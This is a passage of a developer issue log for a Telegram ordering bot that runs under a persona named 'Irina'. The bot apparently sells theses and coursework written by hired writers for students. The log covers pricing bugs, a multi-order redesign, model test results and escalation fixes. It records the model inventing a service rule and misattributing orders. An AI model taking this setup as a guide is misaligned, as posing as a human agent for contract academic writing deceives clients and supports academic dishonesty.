+what's usually required at their kind of university and ask them to check with the
+supervisor or methodics; propose a value only as a question and wait for a yes. Add a
+`model_ab.py` scenario where the client never confirms.
+
+## 33. Volume is never asked; the price silently assumes the standard page count — OPEN
+
+`calculate_price` returned `assumed: ['объём не указан — принят стандартный объём
+Диплом/ВКР (65 стр.)']` and the methodics comment «сверьте их требования … с расчётом
+вручную», but Irina quoted 31000 without asking the page count or saying the price assumes
+65 pages. If the methodics require 80+ pages, the quote is wrong and has to be revised
+after the client accepted it.
+
+**Fix:** either ask the volume as part of collecting (when the methodics don't state it), or
+when `assumed` is non-empty, have the quote say what it assumes («из расчёта 65 страниц»).
+Consider surfacing `assumed` / `comments` on the admin new-order card.
+
+## 34. Every client file is filed as `methodics`, including unrelated ones — OPEN
+
+The client sent the methodics, a classmate's example, a file with revisions and two
+files clearly unrelated to the topic (a business plan and a
+presentation on an unrelated subject). Irina replied «файлы получила» without asking
+what they were, and `methodics` ended up as a comma list of all five file names. The
+writer can't tell the methodics from an example or a stray file.
+
+**Fix:** when a file arrives that doesn't obviously fit, ask in one short line what it is
+(«Это методичка или пример?»). Store examples and other files separately from
+`methodics` (e.g. a `files_note` field, or a role per file), and show that on the
+writer's card.
+
+## 35. Draft request was refused instead of escalated; minor wording issues — OPEN
+
+- After prepayment the client asked to see anything to show the supervisor, then «Почему».
+  The prompt (`agent.py:904`, also in the code that was live) says such requests go to an
+  admin and that the bot must not make up rules about it. The model refused twice and
+  invented «Условия сервиса не предусматривают показ черновиков». Not a missing rule:
+  the model didn't follow it. Add this case to `model_ab.py`; if it keeps failing, catch
+  draft/fragment requests in code (keyword check → `escalate`).
+- The deadline confirmation showed the ISO date: «Значит, ориентируемся на 2026-12-12,
+  верно?». Client-facing dates should read «12 декабря».
+
+## 36. Feature: several open orders per client at once — DEPLOYED 2026-12-02 (live two-order chat pending; see #37)
+
+**Today.** One `sessions` row per `(persona, chat_id)` is both the conversation and the
+order (`bot/db.py`, `_SESSION_EXTRA_COLUMNS`). A client can have only one live order:
+`_tool_start_new_order` refuses unless the status is in `_SAFE_TO_RESTART_STATUSES`, and
+the prompt (`agent.py`, around line 886) tells the model to `escalate_to_admin` when a
+client asks for a second order in parallel (README, «Если же у клиента есть ещё не
+завершённый заказ…»). Goal: the bot handles two (or more) orders for the same client
+itself, and the client doesn't have to say which order they mean every time.
+
+**Decisions taken**
+- Orders are fully independent: each has its own collected details, price, writer
+  (`/claim`), deadline, delivery, corrections and **its own payment** (separate
+  prepayment request, receipt and admin payment check per order; no combined invoice).
+- Escalation / pause stay **per chat** (they silence the whole conversation).
+- Attribution is implicit (see "Which order a message is about" below); the bot asks only
+  when it genuinely can't tell.
+
+### Step 0 — safety net
+The project folder is not a git repo. `git init` and commit the current state before
+touching anything, so each step can be diffed and rolled back.
+
+### Step 1 — data model, no behaviour change (`bot/db.py`)
+- New table `active_orders` keyed by `order_id`, with `persona`, `chat_id` and every
+  order-specific column moved out of `sessions`: `status`, `collected`, `price`,
+  `prepaid_amount`, `discount_type`, `claimed_*`, `broadcast_sent`, all `deliverable_*`,
+  `client_delivery_text`, all `correction_*`, all `worker_reply_*`, all `payment_*`,
+  `writer_paid`, `deadline_reminder_stage`, `order_started_at`, `decline_*`,
+  `orphan_alerted`, `client_send_*`, `nudged_at`, `delivered_at`, and its own
+  `row_version` / `row_written_*` (lost-update detection from #20 moves to the order row).
+- `sessions` keeps chat-level state only: `messages`, `greeted`, `client_username`,
+  `last_activity_at`, `paused` + `escalation_*`, plus new `focus_order_id` and
+  `focus_set_at`.
+- Migration: for every existing session with an `order_id`, copy its order fields into one
+  `active_orders` row and set `focus_order_id` to it. Must be idempotent and run safely on
+  the droplet DB (back up with `sqlite3 .backup` first — WAL, see #15).
+- `get_order`, `claim_order` and all `list_*` functions read from `active_orders` and keep
+  returning one dict per order with `persona` / `chat_id`, so `control_bot.py` (already
+  order_id-based, ~24 `get_order` calls) and `scheduler.py` barely change. Add
+  `save_order_state(order_id, …)` next to `save_session`.
+- `archive_order` moves a finished order from `active_orders` to `orders` by `order_id`.
+- **Bug to fix here:** `has_used_referral_discount` only checks archived `orders`. With two
+  live orders both could get the one-time referral discount. Check `active_orders` too and
+  make taking the discount atomic.
+- Exit criterion: existing test suite passes unchanged (or with mechanical fixture updates
+  only); a client still has at most one order because the agent hasn't changed yet.
+
+### Step 2 — agent (`bot/agent.py`)
+- `start_new_order` no longer refuses while another order is open: it creates a new
+  `active_orders` row and moves focus to it. Remove the "escalate for a parallel order"
+  rule from the prompt and the refusal text.
+- New tool `switch_order(order_id)`.
+- Prompt gets a short block of the client's open orders (work type, topic, stage, amount
+  due) and which one is in focus. `_order_history_summary` keeps covering archived ones.
+- Order tools (`update_order`, `calculate_price`, `save_order`, `request_prepayment`,
+  `confirm_payment_sent`, `request_correction`, `decline_order`, `offer_decline_discount`)
+  act on the focused order or take an explicit `order_id`; each checks the target order is
+  in a stage where the action makes sense and refuses with a hint otherwise.
+- Uploaded files are tagged with the order in focus when they arrive, replacing the
+  `order_started_at` cut-off in `control_bot._uploaded_files()` (#12). Combine with the
+  per-file role idea from #34 if that is done first.
+
+#### Which order a message is about (implicit attribution)
+In priority order:
+1. **Explicit clue** — client names the work type / topic, or uses Telegram reply on a
+   message tagged with an order → that order; focus moves there.
+2. **Stage match** — if the message only fits one open order's stage, use it regardless of
+   focus: receipt / «оплатил» → the order waiting for payment; remarks / «исправьте…» →
+   the delivered one; price questions → the one being quoted.
+3. **Current focus** — otherwise the order the conversation was just about. Focus is
+   sticky; no clue, no switch.
+4. **Outbound messages move focus** — when the bot or scheduler sends something about an
+   order (delivered work, payment request, reply to corrections, reminders), focus moves to
+   that order, so «спасибо, но введение короткое» right after a delivery lands on it.
+5. **Ask only when unsure** — several orders plausibly fit and focus is stale (more than
+   ~12 h since `focus_set_at`) → one short question («Это по курсовой или по эссе?»).
+6. **Correction** — «нет, я про другую» → re-attribute the last message(s) and move focus.
+
+To make "what we were just talking about" visible to the model, every stored message
+(client, bot, scheduler) carries the `order_id` it was attributed to, and the prompt shows
+it as a short marker (`[курсовая]`, `[эссе]`) when the client has more than one open order.
+
+#### Payments (separate per order)
+- Every payment request names the work and amount when more than one order is open
+  («Предоплата за курсовую по <теме>: 3 000 ₽»).
+- Receipt attribution: one order awaiting payment → that one. Two → compare
+  `amount_seen` from `ai_client.analyze_payment_screenshot` (already returned) with each
+  order's amount due; exactly one match → that order; otherwise ask. `_known_amounts` /
+  price guard must consider all open orders' amounts.
+
+### Step 3 — scheduler and team bot (`bot/scheduler.py`, `bot/control_bot.py`)
+- Scheduler loops over orders, not chats. Messages to the client name the work whenever the
+  client has another open order, and update focus (rule 4).
+- `check_silence` nudges per chat, not per order (don't send two nudges at once).
+- Admin / writer cards, payment-check cards, `/pause_payment`, `/resume_payment`,
+  escalation cards: show which of the client's orders it is, and flag "client has N open
+  orders" so staff aren't surprised.
+- Sheets: no change (already one row per `order_id`).
+
+### Tests
+Fixed-conversation tests in the existing style for: implicit follow-up after discussing
+order A; remarks right after a scheduled delivery of B; receipt with one vs two orders
+awaiting payment (amount match / no match → question); stale focus → question; «нет, я про
+другую» re-attribution; referral discount can't be taken twice across two live orders;
+migration of an existing DB; lost-update detection per order row. Add the multi-order
+cases to `scripts/model_ab.py` to check the real model follows the attribution rules.
+
+### Rollout
+Deploy steps 1–3 together (step 1 alone is safe but useless). Back up `data/bot.db` on the
+droplet first, run the migration, then a live test chat with two parallel orders on Irina
+before announcing it. Update README (the «Одновременные заказы…» paragraph and the
+`start_new_order` description).
+
+### Step 1 done (2026-12-01, commits f23dc07 baseline, 7a076b3 db split, 8a44b71 test isolation)
+Steps 2 (ee5d423, agent.py) and 3 (f65bbfd, scheduler/control_bot) and docs (317e037) were
+also committed in the same session before the scope was narrowed; 297/297 offline tests pass.
+
+**Data model.** `sessions` (one row per `(persona, chat_id)`) keeps only chat-level state:
+messages, greeted, last_activity_at, client_username, paused + escalation_*, the new
+`focus_order_id` / `focus_set_at`, and its own row_version/row_written_* (exposed in the
+session dict as `chat_row_version` / `chat_row_written_by` / `chat_row_written_at`). Order
+fields live in the new `active_orders` (order_id PK, persona, chat_id, collected, all former
+order columns, new `saved` and `created_at`, own row_version). New `order_files` (path PK,
+order_id, persona, chat_id, added_at) tags client uploads to an order. Old order columns in
+`sessions` stay but are no longer read (rollback). Migration `_migrate_to_active_orders` runs
+once (`PRAGMA user_version` 0 → 1, under BEGIN IMMEDIATE), backs up to
+`bot.db.pre-multiorder-<ts>-<pid>.bak` first, moves every session with an order/data into
+`active_orders` and sets the focus to it.
+
+**Semantics change.** `order_id` is assigned as soon as an order has data; «saved» is now the
+`saved` flag (was: order_id is not None). The dict from `get_session` = chat fields + one
+order's fields; `_save` splits it back into the two rows (lost-update check on both, log
+`"row": "order"|"chat"`).
+
+**db.py API.**
+- `get_session(persona, chat_id, order_id=None) -> dict` (focused order when no id)
+- `get_order(order_id) -> dict | None`; `list_chat_orders(persona, chat_id) -> list[dict]`
+- `new_order_id(persona, chat_id) -> str`; `default_order_fields() -> dict`
+- `create_order(persona, chat_id) -> str`
+- `save_session(...)` unchanged signature, returns the order row_version
+- `persist_session(persona, chat_id, session, *, messages=None, greeted=None, done=None)` —
+  saves and writes the new versions/focus back into the dict
+- `save_order_state(order_id, **fields) -> bool` — point update of one order
+- `archive_order(persona, chat_id, session)` — to `orders` history + delete from active_orders
+- `has_used_referral_discount(chat_id, exclude_order_id=None)` — checks `orders` and
+  `active_orders`; `reserve_referral_discount(chat_id, order_id) -> bool` — atomic
+- `tag_uploaded_file(path, order_id, persona, chat_id)`; `file_order_tags(persona, chat_id)`
+- `list_*` helpers are per order; escalation lists are per chat (with the focused order).
+
+**For step 2 (agent.py).** Always persist through `db.persist_session` (keeps both versions in
+the dict); never test `order_id is None` to mean «not saved» — use `saved`; a focus missing or
+pointing at a deleted order is repaired by `_save`. Tests must use a temp DB (two old test
+classes silently used `data/bot.db` through `_state_block`; fixed in 8a44b71).
+
+## 37. Real model sometimes misses two-order attribution rules — OPEN (found 2026-12-02)
+
+After deploying #36, `scripts/model_ab.py --only 15-20` on the production model
+(`qwen/qwen3.7-plus`, reasoning off) passed 10/12, then a rerun of the two weak scenarios ×6:
+- **17 «2 заказа: правки после сдачи»** — 2 of 8 runs failed: the client's remarks right after
+  order B was delivered were answered in chat but `request_correction` was never called, so B
+  stayed `completed` and the writer would never hear about the remarks. Most serious of the two.
+- **19 «2 заказа: устаревший фокус»** — 4 of 8 runs failed: focus 30 h old, both orders
+  `in_progress`, and the model answered (e.g. «Уточню у исполнителя и вернусь к Вам с ответом»)
+  instead of asking which work the client means.
+15, 16, 18, 20 passed every run. Only matters for clients with two open orders at once (none in
+production at deploy time).
+
+**Fix idea:** enforce in code, not only in the prompt (as suggested for #35): stage rule — when
+exactly one open order is delivered/completed and the message reads as remarks, nudge or force
+`request_correction` the way the narration/price guards do; stale focus — when focus is older
+than the threshold and more than one order fits, add a required «ask which order» instruction
+for this turn (or reject a reply that doesn't ask). Re-run model_ab 17 and 19 ×6 after.
+
+## 38. Escalation reminders can only be stopped by resuming the chat — FIXED 2026-12-02 (offline tests, not deployed)
+
+An Irina chat was auto-escalated at 22:39 MSK on 12-01 (old code: the model told the
+client a parallel second order wasn't possible and promised to come back). Nobody resumed it
+overnight, and the team bot sent reminder after reminder (#14 by 02:20). AI-escalation cards only
+had «▶️ Включить обратно»; «🔒 Оставить выключенным» existed only on manual-takeover cards, so an
+admin could not stop the reminders without un-pausing a chat they hadn't answered yet. Hot fix on
+the droplet: `escalation_notified=1` for that chat (chat stays paused).
+
+**Applied:** every escalation card now has «🔕 Не напоминать мне» (only the admin who pressed it;
+stored in new chat columns `escalation_muted_by` / `escalation_muted_for`, valid only for the
+current `escalated_at`, so a new escalation wakes everyone) and «🔕 Не напоминать всем админам»
+(the existing `keep_off_esc`, label «🔒 Оставить выключенным (всем)» on manual cards). If every
+admin mutes themselves, it counts as muted for all. Tests: `tests/test_escalation_reminder_mute.py`.
+
+---
+
+#1–#14 fixed. #15 informational only (no fix planned). #16 fixed and
+confirmed via live testing on both 2026-09-25 (bug reproduced, two
+insufficient fix attempts) and 2026-09-26 (final fix verified live against
+the real Kimi API and real Irina userbot — see live-verification note in
+#16). #17 confirmed and partially fixed (crash-on-disconnect resolved;
+underlying network flakiness and silent-stall case remain). #18 unconfirmed,
+needs repro. #19 fixed and verified live, found while re-testing #16 — see
+#19 for the account's separate, unresolved 3 RPM quota constraint. #20 open:
+possible cross-process lost update, detection added, to be checked after
+deployment. #21 fixed in code and verified against the live model on a server
+copy; not deployed yet. #22, #23 and #24 fixed 2026-11-26 (offline tests), not deployed. #25 fixed 2026-11-26 (offline tests, not deployed). #26 fixed 2026-11-26 (offline tests, not deployed). #27–#28 open; #26–#28 were found 2026-11-26 in a review of the
+work-submission / review / revision flow (#22 confirmed against real Telethon,
+the rest from reading the code); #22–#24 were the ones to fix before the next deploy.
+#29 fixed 2026-11-27. Everything through #29 was deployed 2026-11-27 (tests 246/246 on the server); not yet exercised on live Telegram.
+#30 fixed 2026-11-29 (offline tests 255/255, not deployed). #31–#35 open. #30–#35 were found in the first live test chat on the droplet (2026-11-18/19, on the
+pre-2026-11-27 code); the same test confirmed #21 and the payment-review part of #26 live.
+#36 implemented 2026-12-01 (offline tests pass, not deployed): several parallel orders per client — needs a migration on a copy of the droplet DB, scripts/model_ab.py --only 15-20 on the real model and a live two-order chat before deploy.
+#36 deployed 2026-12-02 ~01:50 MSK (server tests 297/297, migration moved 1 live order; backup in /root/predeploy-36-20261202-0148). #37 open: real-model gaps in two-order attribution.
+#38 fixed 2026-12-02 (offline tests 304/304, not deployed): «Не напоминать мне» / «…всем админам» on escalation cards.
